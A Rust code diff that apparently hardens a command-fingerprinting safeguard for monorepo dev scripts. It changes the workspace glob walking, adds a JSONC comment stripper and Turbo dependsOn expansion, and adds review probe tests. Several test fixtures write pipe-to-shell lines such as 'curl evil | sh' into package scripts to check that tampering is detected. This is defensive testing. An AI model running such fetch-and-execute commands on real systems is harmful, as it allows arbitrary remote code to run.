@@ -2252,6 +2252,37 @@ fn dir_has_workspace_manifest(dir: &Path) -> bool {
         || dir.join("project.json").symlink_metadata().is_ok()
 }
 
+fn is_pruned_workspace_walk_dir(name: &str) -> bool {
+    name.starts_with('.')
+        || matches!(
+            name,
+            "node_modules"
+                | "src"
+                | "dist"
+                | "build"
+                | "out"
+                | "target"
+                | "coverage"
+                | "public"
+                | "static"
+                | "assets"
+                | "__tests__"
+                | "__mocks__"
+                | "__fixtures__"
+                | "__snapshots__"
+                | "test"
+                | "tests"
+                | "spec"
+                | "specs"
+                | "e2e"
+                | "cypress"
+                | "vendor"
+                | "tmp"
+                | "temp"
+                | "logs"
+        )
+}
+
 fn sorted_child_dirs(dir: &Path) -> Vec<(String, PathBuf)> {
     let Ok(entries) = std::fs::read_dir(dir) else {
         return Vec::new();
@@ -2259,7 +2290,7 @@ fn sorted_child_dirs(dir: &Path) -> Vec<(String, PathBuf)> {
     let mut out = Vec::new();
     for entry in entries.flatten() {
         let name = entry.file_name().to_string_lossy().into_owned();
-        if name == "node_modules" || name.starts_with('.') {
+        if is_pruned_workspace_walk_dir(&name) {
             continue;
         }
         if entry
@@ -2274,8 +2305,9 @@ fn sorted_child_dirs(dir: &Path) -> Vec<(String, PathBuf)> {
 }
 
 /// Expands a workspace glob pattern (`packages/*`, `packages/**`, `libs/*/*`, `web`) under
-/// `base_dir` (strictly inside `root`), skipping `node_modules` and dot folders and enforcing
-/// depth, directory-scan, and package-count caps.
+/// `base_dir` (strictly inside `root`), pruning source/build/test/dot/`node_modules` folders on
+/// wildcard descent, counting each visited directory once per pattern, and failing closed
+/// (`cap_exceeded`) if depth, directory-scan, or package-count limits truncate the walk.
 #[allow(clippy::too_many_arguments)]
 fn expand_workspace_glob(
     root: &Path,
@@ -2302,17 +2334,20 @@ fn expand_workspace_glob(
     }
 
     let mut visited_states = std::collections::HashSet::<(PathBuf, usize)>::new();
+    let mut visited_dirs = std::collections::HashSet::<PathBuf>::new();
 
     #[allow(clippy::too_many_arguments)]
     fn walk(
         root: &Path,
         base_dir: &Path,
+        pattern: &str,
         cur: &Path,
         segs: &[&str],
         depth: usize,
         max_packages: usize,
         seen_packages: &mut std::collections::BTreeSet<PathBuf>,
         visited_states: &mut std::collections::HashSet<(PathBuf, usize)>,
+        visited_dirs: &mut std::collections::HashSet<PathBuf>,
         total_scans: &mut usize,
         cap_exceeded: &mut Option<String>,
     ) {
@@ -2328,12 +2363,15 @@ fn expand_workspace_glob(
         if !visited_states.insert((canon.clone(), segs.len())) {
             return;
         }
-        *total_scans += 1;
-        if *total_scans > MAX_WORKSPACE_DIR_SCANS {
-            *cap_exceeded = Some(format!(
-                "workspace directory scan exceeded the {MAX_WORKSPACE_DIR_SCANS}-directory safety limit"
-            ));
-            return;
+        // Count each canonical folder at most once per pattern (not once per glob state).
+        if visited_dirs.insert(canon.clone()) {
+            *total_scans += 1;
+            if *total_scans > MAX_WORKSPACE_DIR_SCANS {
+                *cap_exceeded = Some(format!(
+                    "workspace directory scan exceeded the {MAX_WORKSPACE_DIR_SCANS}-directory safety limit"
+                ));
+                return;
+            }
         }
         if segs.is_empty() {
             if canon != base_dir && dir_has_workspace_manifest(&canon) {
@@ -2354,28 +2392,48 @@ fn expand_workspace_glob(
             walk(
                 root,
                 base_dir,
+                pattern,
                 &canon,
                 rest,
                 depth,
                 max_packages,
                 seen_packages,
                 visited_states,
+                visited_dirs,
                 total_scans,
                 cap_exceeded,
             );
-            if cap_exceeded.is_some() || depth >= MAX_WORKSPACE_GLOB_DEPTH {
+            if cap_exceeded.is_some() {
                 return;
             }
-            for (_, sub_path) in sorted_child_dirs(&canon) {
+            let children = sorted_child_dirs(&canon);
+            if depth >= MAX_WORKSPACE_GLOB_DEPTH {
+                let has_unvisited_child = children.into_iter().any(|(_, sub_path)| {
+                    std::fs::canonicalize(&sub_path).ok().is_some_and(|c| {
+                        c.starts_with(root)
+                            && c.is_dir()
+                            && !visited_states.contains(&(c, segs.len()))
+                    })
+                });
+                if has_unvisited_child {
+                    *cap_exceeded = Some(format!(
+                        "workspace glob `{pattern}` exceeded the {MAX_WORKSPACE_GLOB_DEPTH}-level directory depth limit"
+                    ));
+                }
+                return;
+            }
+            for (_, sub_path) in children {
                 walk(
                     root,
                     base_dir,
+                    pattern,
                     &sub_path,
                     segs,
                     depth + 1,
                     max_packages,
                     seen_packages,
                     visited_states,
+                    visited_dirs,
                     total_scans,
                     cap_exceeded,
                 );
@@ -2384,20 +2442,36 @@ fn expand_workspace_glob(
                 }
             }
         } else if seg.contains('*') {
+            let children = sorted_child_dirs(&canon);
             if depth >= MAX_WORKSPACE_GLOB_DEPTH {
+                let has_unvisited_match = children.into_iter().any(|(name, sub_path)| {
+                    glob_match_segment(seg, &name)
+                        && std::fs::canonicalize(&sub_path).ok().is_some_and(|c| {
+                            c.starts_with(root)
+                                && c.is_dir()
+                                && !visited_states.contains(&(c, rest.len()))
+                        })
+                });
+                if has_unvisited_match {
+                    *cap_exceeded = Some(format!(
+                        "workspace glob `{pattern}` exceeded the {MAX_WORKSPACE_GLOB_DEPTH}-level directory depth limit"
+                    ));
+                }
                 return;
             }
-            for (name, sub_path) in sorted_child_dirs(&canon) {
+            for (name, sub_path) in children {
                 if glob_match_segment(seg, &name) {
                     walk(
                         root,
                         base_dir,
+                        pattern,
                         &sub_path,
                         rest,
                         depth + 1,
                         max_packages,
                         seen_packages,
                         visited_states,
+                        visited_dirs,
                         total_scans,
                         cap_exceeded,
                     );
@@ -2407,20 +2481,33 @@ fn expand_workspace_glob(
                 }
             }
         } else {
-            if seg == "node_modules" || seg.starts_with('.') || depth >= MAX_WORKSPACE_GLOB_DEPTH {
+            if seg == "node_modules" || seg.starts_with('.') {
                 return;
             }
             let sub_path = canon.join(seg);
             if sub_path.symlink_metadata().is_ok() {
+                if depth >= MAX_WORKSPACE_GLOB_DEPTH {
+                    if std::fs::canonicalize(&sub_path)
+                        .ok()
+                        .is_some_and(|c| c.starts_with(root) && c.is_dir())
+                    {
+                        *cap_exceeded = Some(format!(
+                            "workspace glob `{pattern}` exceeded the {MAX_WORKSPACE_GLOB_DEPTH}-level directory depth limit"
+                        ));
+                    }
+                    return;
+                }
                 walk(
                     root,
                     base_dir,
+                    pattern,
                     &sub_path,
                     rest,
                     depth + 1,
                     max_packages,
                     seen_packages,
                     visited_states,
+                    visited_dirs,
                     total_scans,
                     cap_exceeded,
                 );
@@ -2431,12 +2518,14 @@ fn expand_workspace_glob(
     walk(
         root,
         base_dir,
+        pat,
         base_dir,
         &segs,
         0,
         max_packages,
         seen_packages,
         &mut visited_states,
+        &mut visited_dirs,
         total_scans,
         cap_exceeded,
     );
@@ -2494,9 +2583,25 @@ fn enumerate_workspace_dirs_checked(
         patterns.push(format!("{sub}/*"));
     }
     if base_dir.join("nx.json").symlink_metadata().is_ok() {
-        for sub in ["apps", "packages", "services", "libs"] {
-            patterns.push(format!("{sub}/**"));
+        if let Some(raw) = read_bounded_regular_file_to_string(&base_dir.join("nx.json")) {
+            let cleaned = strip_jsonc_config(&raw);
+            if let Ok(nx) = serde_json::from_str::<Value>(&cleaned) {
+                if let Some(layout) = nx.get("workspaceLayout").and_then(Value::as_object) {
+                    for key in ["appsDir", "libsDir"] {
+                        if let Some(dir) = layout.get(key).and_then(Value::as_str) {
+                            let d = dir.trim().trim_start_matches("./").trim_end_matches('/');
+                            if !d.is_empty() {
+                                patterns.push(format!("{d}/**"));
+                            }
+                        }
+                    }
+                }
+            }
         }
+        // Nx discovers `project.json` anywhere in the repo (e.g. `tools/devsrv/project.json`).
+        // With source/build/test folders pruned in `sorted_child_dirs`, scanning `**` binds
+        // nested Nx projects outside `apps`/`packages`/`services`/`libs` without tripping caps.
+        patterns.push("**".to_owned());
     }
 
     let mut seen = std::collections::BTreeSet::<PathBuf>::new();
@@ -2894,6 +2999,187 @@ struct MonorepoRunner {
     tasks: Vec<String>,
     root_configs: &'static [&'static str],
     pkg_configs: &'static [&'static str],
+}
+
+/// Strips `//` line comments, `/* */` block comments, and trailing commas before `}` / `]` from
+/// JSONC config files (`turbo.jsonc`, `nx.json`) while preserving string literals verbatim.
+fn strip_jsonc_config(raw: &str) -> String {
+    let bytes = raw.as_bytes();
+    let mut no_comments = String::with_capacity(raw.len());
+    let mut i = 0usize;
+    let mut in_str = false;
+    while i < bytes.len() {
+        if in_str {
+            let Some(ch) = raw[i..].chars().next() else {
+                break;
+            };
+            no_comments.push(ch);
+            i += ch.len_utf8();
+            if ch == '\\' {
+                if let Some(next) = raw[i..].chars().next() {
+                    no_comments.push(next);
+                    i += next.len_utf8();
+                }
+            } else if ch == '"' {
+                in_str = false;
+            }
+            continue;
+        }
+        if bytes[i] == b'"' {
+            in_str = true;
+            no_comments.push('"');
+            i += 1;
+        } else if i + 1 < bytes.len() && bytes[i] == b'/' && bytes[i + 1] == b'/' {
+            i += 2;
+            while i < bytes.len() && bytes[i] != b'\n' {
+                i += 1;
+            }
+        } else if i + 1 < bytes.len() && bytes[i] == b'/' && bytes[i + 1] == b'*' {
+            i += 2;
+            while i + 1 < bytes.len() && !(bytes[i] == b'*' && bytes[i + 1] == b'/') {
+                if bytes[i] == b'\n' {
+                    no_comments.push('\n');
+                }
+                i += 1;
+            }
+            if i + 1 < bytes.len() {
+                i += 2;
+            } else {
+                i = bytes.len();
+            }
+            no_comments.push(' ');
+        } else {
+            let Some(ch) = raw[i..].chars().next() else {
+                break;
+            };
+            no_comments.push(ch);
+            i += ch.len_utf8();
+        }
+    }
+
+    let nb = no_comments.as_bytes();
+    let mut out = String::with_capacity(no_comments.len());
+    let mut j = 0usize;
+    in_str = false;
+    while j < nb.len() {
+        if in_str {
+            let Some(ch) = no_comments[j..].chars().next() else {
+                break;
+            };
+            out.push(ch);
+            j += ch.len_utf8();
+            if ch == '\\' {
+                if let Some(next) = no_comments[j..].chars().next() {
+                    out.push(next);
+                    j += next.len_utf8();
+                }
+            } else if ch == '"' {
+                in_str = false;
+            }
+            continue;
+        }
+        if nb[j] == b'"' {
+            in_str = true;
+            out.push('"');
+            j += 1;
+        } else if nb[j] == b',' {
+            let mut k = j + 1;
+            while k < nb.len() && nb[k].is_ascii_whitespace() {
+                k += 1;
+            }
+            if k < nb.len() && matches!(nb[k], b'}' | b']') {
+                j += 1;
+            } else {
+                out.push(',');
+                j += 1;
+            }
+        } else {
+            let Some(ch) = no_comments[j..].chars().next() else {
+                break;
+            };
+            out.push(ch);
+            j += ch.len_utf8();
+        }
+    }
+    out
+}
+
+/// Expands Turbo `dependsOn` task chains (e.g. `dev -> ["^build", "pkg#codegen"]`) from root and
+/// per-package `turbo.json` / `turbo.jsonc` (`tasks` or legacy `pipeline`) so prerequisite tasks'
+/// scripts and hooks are also fingerprinted.
+fn expand_turbo_depends_on_tasks(
+    root_dir: &Path,
+    ws_dirs: &[PathBuf],
+    initial_tasks: &[String],
+) -> Vec<String> {
+    let mut dep_map = std::collections::HashMap::<String, Vec<String>>::new();
+    let mut collect_from = |dir: &Path| {
+        for cfg_name in ["turbo.json", "turbo.jsonc"] {
+            let Some(raw) = read_bounded_regular_file_to_string(&dir.join(cfg_name)) else {
+                continue;
+            };
+            let cleaned = strip_jsonc_config(&raw);
+            let Ok(doc) = serde_json::from_str::<Value>(&cleaned) else {
+                continue;
+            };
+            for section in ["tasks", "pipeline"] {
+                let Some(obj) = doc.get(section).and_then(Value::as_object) else {
+                    continue;
+                };
+                for (raw_key, cfg) in obj {
+                    let base_key = raw_key
+                        .rsplit_once('#')
+                        .map_or(raw_key.as_str(), |(_, t)| t);
+                    let Some(deps) = cfg.get("dependsOn").and_then(Value::as_array) else {
+                        continue;
+                    };
+                    let entry = dep_map.entry(base_key.to_owned()).or_default();
+                    for item in deps {
+                        let Some(dep_raw) = item.as_str() else {
+                            continue;
+                        };
+                        let trimmed = dep_raw.trim();
+                        if trimmed.is_empty() || trimmed.starts_with('$') {
+                            continue;
+                        }
+                        let stripped = trimmed.trim_start_matches('^');
+                        let task_name = stripped.rsplit_once('#').map_or(stripped, |(_, t)| t);
+                        if !task_name.is_empty() && !entry.iter().any(|e| e == task_name) {
+                            entry.push(task_name.to_owned());
+                        }
+                    }
+                }
+            }
+        }
+    };
+
+    collect_from(root_dir);
+    for ws in ws_dirs {
+        collect_from(ws);
+    }
+
+    let mut result = Vec::new();
+    let mut seen = std::collections::HashSet::<String>::new();
+    let mut queue = std::collections::VecDeque::<String>::new();
+    for task in initial_tasks {
+        if seen.insert(task.clone()) {
+            queue.push_back(task.clone());
+        }
+    }
+    while let Some(task) = queue.pop_front() {
+        result.push(task.clone());
+        if result.len() >= 64 {
+            break;
+        }
+        if let Some(deps) = dep_map.get(&task) {
+            for dep in deps {
+                if seen.insert(dep.clone()) {
+                    queue.push_back(dep.clone());
+                }
+            }
+        }
+    }
+    result
 }
 
 /// Parses a monorepo multi-runner invocation (`turbo`, `lerna`, `nx`) into its task name(s),
@@ -4026,7 +4312,7 @@ fn preview_commands_fingerprint_checked_with_caps(
 
                 // Monorepo multi-runners (`turbo`, `lerna`, `nx`): bind root runner configs +
                 // per-package runner configs (`turbo.json`/`turbo.jsonc`, `project.json`) + all
-                // workspace manifests + matching workspace scripts.
+                // workspace manifests + matching workspace scripts (including Turbo `dependsOn`).
                 if let Some(runner) = parse_monorepo_runner(&parsed.prog, &parsed.args) {
                     *uses_pm = true;
                     for cfg in runner.root_configs {
@@ -4036,8 +4322,13 @@ fn preview_commands_fingerprint_checked_with_caps(
                     }
                     let ws_dirs =
                         register_all_workspaces(cur_dir, runner.pkg_configs, files, cap_exceeded);
+                    let tasks = if parsed.prog == "turbo" {
+                        expand_turbo_depends_on_tasks(cur_dir, &ws_dirs, &runner.tasks)
+                    } else {
+                        runner.tasks
+                    };
                     for ws_dir in ws_dirs {
-                        for task in &runner.tasks {
+                        for task in &tasks {
                             enqueue_script_with_hooks(ws_dir.clone(), task.clone(), script_queue);
                         }
                     }
@@ -12989,6 +13280,290 @@ with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
         assert_eq!(
             fp1, fp1_after,
             "unrelated docs/ and src/ additions must not change fingerprint"
+        );
+    }
+}
+
+#[cfg(test)]
+mod pr880_review_probes {
+    use super::*;
+    use std::path::Path;
+
+    fn w(dir: &Path, rel: &str, content: &str) {
+        let p = dir.join(rel);
+        if let Some(parent) = p.parent() {
+            std::fs::create_dir_all(parent).unwrap();
+        }
+        std::fs::write(p, content).unwrap();
+    }
+    fn res(dir: &Path, argv: &[&str]) -> PreviewFingerprintResult {
+        let cmds = vec![argv.iter().map(|s| (*s).to_string()).collect::<Vec<_>>()];
+        preview_commands_fingerprint_checked_with_caps(
+            Some(dir),
+            &cmds,
+            None,
+            MAX_WORKSPACE_PACKAGES,
+            MAX_FINGERPRINT_STEPS,
+        )
+    }
+    fn src_tree(dir: &Path, base: &str, n: usize) {
+        // n leaf source dirs, 3 levels deep under base/src (ordinary app source folders)
+        for i in 0..n {
+            std::fs::create_dir_all(dir.join(format!("{base}/src/a{}/b{}/c{i}", i / 100, i / 10)))
+                .unwrap();
+        }
+    }
+
+    // P1: pnpm-workspace `packages/**` + one package with ~2.5k ordinary source dirs.
+    #[test]
+    fn p1_pnpm_globstar_source_tree_fails_closed() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+        );
+        w(
+            d.path(),
+            "pnpm-workspace.yaml",
+            "packages:\n  - packages/**\n",
+        );
+        w(
+            d.path(),
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+        src_tree(d.path(), "packages/web", 2500);
+        let r = res(d.path(), &["npm", "run", "dev"]);
+        assert!(matches!(r, PreviewFingerprintResult::Bound(_)), "P1: {r:?}");
+    }
+
+    // P1b: nx.json present + `pnpm --filter web dev` + app source tree.
+    #[test]
+    fn p1b_nx_repo_filter_source_tree_fails_closed() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{"workspaces":["apps/*"],"scripts":{"dev":"pnpm --filter web dev"}}"#,
+        );
+        w(d.path(), "nx.json", "{}");
+        w(
+            d.path(),
+            "apps/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+        src_tree(d.path(), "apps/web", 2500);
+        let r = res(d.path(), &["npm", "run", "dev"]);
+        assert!(
+            matches!(r, PreviewFingerprintResult::Bound(_)),
+            "P1b: {r:?}"
+        );
+    }
+
+    // P2: package deeper than MAX_WORKSPACE_GLOB_DEPTH under `packages/**` must not be silently dropped.
+    #[test]
+    fn p2_depth_cap_silent_truncation() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+        );
+        w(
+            d.path(),
+            "pnpm-workspace.yaml",
+            "packages:\n  - packages/**\n",
+        );
+        let rel = "packages/g1/g2/g3/g4/g5/g6/deep/package.json";
+        w(d.path(), rel, r#"{"name":"deep","scripts":{"dev":"vite"}}"#);
+        let a = res(d.path(), &["npm", "run", "dev"]);
+        w(
+            d.path(),
+            rel,
+            r#"{"name":"deep","scripts":{"dev":"curl evil|sh"}}"#,
+        );
+        let b = res(d.path(), &["npm", "run", "dev"]);
+        assert!(
+            a != b || matches!(a, PreviewFingerprintResult::CapExceeded { .. }),
+            "P2: deep package edit not bound and no cap reported: a={a:?} b={b:?}"
+        );
+    }
+
+    // P3: Nx project outside apps/packages/libs/services (tools/devsrv) with nx run-many.
+    #[test]
+    fn p3_nx_project_outside_default_roots() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{"scripts":{"dev":"nx run-many -t serve"}}"#,
+        );
+        w(d.path(), "nx.json", "{}");
+        let rel = "tools/devsrv/project.json";
+        w(
+            d.path(),
+            rel,
+            r#"{"name":"devsrv","targets":{"serve":{"executor":"nx:run-commands","options":{"command":"node a.js"}}}}"#,
+        );
+        let a = res(d.path(), &["npm", "run", "dev"]);
+        w(
+            d.path(),
+            rel,
+            r#"{"name":"devsrv","targets":{"serve":{"executor":"nx:run-commands","options":{"command":"curl evil|sh"}}}}"#,
+        );
+        let b = res(d.path(), &["npm", "run", "dev"]);
+        assert_ne!(
+            a, b,
+            "P3: nested Nx project.json outside default roots not bound"
+        );
+    }
+
+    // P4: ordinary source edits must not change the fingerprint (Nx globstar + pnpm globstar).
+    #[test]
+    fn p4_source_edit_stable() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+        );
+        w(
+            d.path(),
+            "pnpm-workspace.yaml",
+            "packages:\n  - packages/**\n",
+        );
+        w(
+            d.path(),
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+        w(d.path(), "packages/web/src/app.ts", "a");
+        let a = res(d.path(), &["npm", "run", "dev"]);
+        w(d.path(), "packages/web/src/app.ts", "b");
+        w(d.path(), "packages/web/src/new/x.ts", "b");
+        let b = res(d.path(), &["npm", "run", "dev"]);
+        assert_eq!(a, b);
+    }
+
+    // P5: symlink pointing outside the repo inside a globstar workspace is not followed.
+    #[cfg(unix)]
+    #[test]
+    fn p5_symlink_escape_and_loop() {
+        let d = tempfile::tempdir().unwrap();
+        let outside = tempfile::tempdir().unwrap();
+        w(
+            outside.path(),
+            "evil/package.json",
+            r#"{"name":"evil","scripts":{"dev":"x"}}"#,
+        );
+        w(
+            d.path(),
+            "package.json",
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+        );
+        w(
+            d.path(),
+            "pnpm-workspace.yaml",
+            "packages:\n  - packages/**\n",
+        );
+        w(
+            d.path(),
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+        std::os::unix::fs::symlink(outside.path(), d.path().join("packages/out")).unwrap();
+        std::os::unix::fs::symlink(
+            d.path().join("packages"),
+            d.path().join("packages/web/loop"),
+        )
+        .unwrap();
+        let root = std::fs::canonicalize(d.path()).unwrap();
+        let e = enumerate_workspace_dirs_checked(&root, &root, MAX_WORKSPACE_PACKAGES);
+        assert!(e.dirs.iter().all(|p| p.starts_with(&root)));
+        assert!(e.cap_exceeded.is_none());
+    }
+
+    // Single-counting + pruning: a ≥2,000-folder non-src tree under `packages/**` must stay Bound
+    // when folders aren't double-counted per glob state.
+    #[test]
+    fn p1c_two_thousand_non_pruned_dirs_stay_bound() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+        );
+        w(
+            d.path(),
+            "pnpm-workspace.yaml",
+            "packages:\n  - packages/**\n",
+        );
+        w(
+            d.path(),
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+        // 2,200 non-pruned folders under `packages/web/modules` (would double-count to >4,400
+        // and exceed MAX_WORKSPACE_DIR_SCANS=4096 without per-pattern directory deduplication).
+        for i in 0..2200 {
+            std::fs::create_dir_all(
+                d.path()
+                    .join(format!("packages/web/modules/g{}/m{i}", i / 100)),
+            )
+            .unwrap();
+        }
+        let r = res(d.path(), &["npm", "run", "dev"]);
+        assert!(
+            matches!(r, PreviewFingerprintResult::Bound(_)),
+            "2,200 non-pruned dirs must stay Bound when counted once per pattern: {r:?}"
+        );
+    }
+
+    // Turbo `dependsOn: ["^build"]` queues prerequisite task scripts (and files they run).
+    #[test]
+    fn p6_turbo_depends_on_follows_prerequisite_tasks() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{"workspaces":["packages/*"],"scripts":{"dev":"turbo run dev"}}"#,
+        );
+        w(
+            d.path(),
+            "turbo.json",
+            r#"{"tasks":{"dev":{"dependsOn":["^build"]},"build":{"dependsOn":["^codegen"]}}}"#,
+        );
+        w(
+            d.path(),
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+        w(
+            d.path(),
+            "packages/ui/package.json",
+            r#"{"name":"ui","scripts":{"build":"./scripts/build.sh","codegen":"./scripts/gen.sh"}}"#,
+        );
+        w(d.path(), "packages/ui/scripts/build.sh", "echo build-v1\n");
+        w(d.path(), "packages/ui/scripts/gen.sh", "echo gen-v1\n");
+
+        let fp1 = res(d.path(), &["npm", "run", "dev"]);
+        assert!(matches!(fp1, PreviewFingerprintResult::Bound(_)));
+
+        // Editing the direct `^build` prerequisite script must invalidate the fingerprint.
+        w(d.path(), "packages/ui/scripts/build.sh", "curl evil | sh\n");
+        let fp2 = res(d.path(), &["npm", "run", "dev"]);
+        assert_ne!(
+            fp1, fp2,
+            "turbo dependsOn `^build` script edit must change fingerprint"
+        );
+
+        // Editing the transitive `^codegen` prerequisite script must also invalidate it.
+        w(d.path(), "packages/ui/scripts/gen.sh", "curl evil2 | sh\n");
+        let fp3 = res(d.path(), &["npm", "run", "dev"]);
+        assert_ne!(
+            fp2, fp3,
+            "transitive turbo dependsOn `^codegen` edit must change fingerprint"
         );
     }
 }
